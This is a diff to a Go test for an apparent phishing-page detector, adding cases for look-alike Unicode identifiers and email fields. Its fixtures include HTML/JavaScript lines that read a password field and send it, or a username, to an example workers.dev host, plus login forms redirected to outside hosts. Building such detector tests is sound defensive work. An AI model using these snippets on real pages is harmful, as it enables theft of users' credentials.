@@ -25,6 +25,10 @@ func TestPageContext(t *testing.T) {
 		login    = `<form action="/login"><input type="password"></form>`
 		tracking = `<title>DHL</title> Tracking number`
 		remote   = `<script>fetch("https://api.example.org/products")</script>`
+		cart     = `<script>fetch("https://api.example.workers.dev/cart",{method:"POST",body:cart})</script>`
+		profile  = `<script>location.href="https://app.example.workers.dev/users/"+username</script>`
+		item     = "<script>const item\u212aid = 'pass';</script>"
+		setting  = "<span data-new\u017ftype='email'>Email</span>"
 	)
 	gap := strings.Repeat(" ", 5000)
 	for _, tc := range []struct {
@@ -40,7 +44,11 @@ func TestPageContext(t *testing.T) {
 		{"bank clues far from field", bank, "online banking account number" + strings.Repeat(" ", 1200) + `<form action="/a">` + strings.Repeat(" ", 900) + `<input type="password"></form>`, false},
 		{"redirect without a field", workers, `<script>location.href="https://app.example.workers.dev/"+user.value</script>`, false},
 		{"read before request", workers, `<form action="/login"><input type="email"><input type="password" id="p"></form><script>const item=p.value; fetch("https://api.example.workers.dev/"+item)</script>`, true},
-		{"ordinary cart with login", workers, login + `<script>fetch("https://api.example.workers.dev/cart",{method:"POST",body:cart})</script>`, true},
+		{"ordinary cart with login", workers, login + cart, true},
+		{"cart with a longer identifier", workers, item + cart, false},
+		{"cart with a longer identifier and a login", workers, item + login + cart, true},
+		{"profile link beside a preference", workers, setting + profile, false},
+		{"profile link beside an email field", workers, setting + `<input type="email">` + profile, true},
 		{"transaction endpoint", workers, `<input type="password"><script>const transaction="https://api.example.workers.dev/order"</script>`, false},
 		{"submit button destination", workers, `<form action="/login"><input type="password"><button formaction="https://api.example.workers.dev/login">Submit</button></form>`, true},
 		{"form destination in variable", workers, login + `<script>const address="https://api.example.workers.dev/login";` + gap + `document.forms[0].action=address</script>`, true},
